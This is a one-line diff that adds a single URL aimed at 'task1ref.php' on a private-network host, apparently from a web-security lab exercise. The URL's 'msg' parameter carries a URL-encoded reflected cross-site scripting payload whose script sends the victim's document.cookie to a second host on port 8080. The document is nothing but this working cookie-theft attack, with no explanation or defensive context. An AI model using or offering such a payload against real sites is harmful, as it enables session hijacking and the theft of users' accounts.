@@ -1,0 +1,1 @@
+http://192.168.1.203:80/task1ref.php?msg=%3Cscript%3Enew%20Image%28%29.src%3D%22http://192.168.1.201:8080/%3Fc%3D%22%2BencodeURIComponent%28document.cookie%29%3C/script%3E
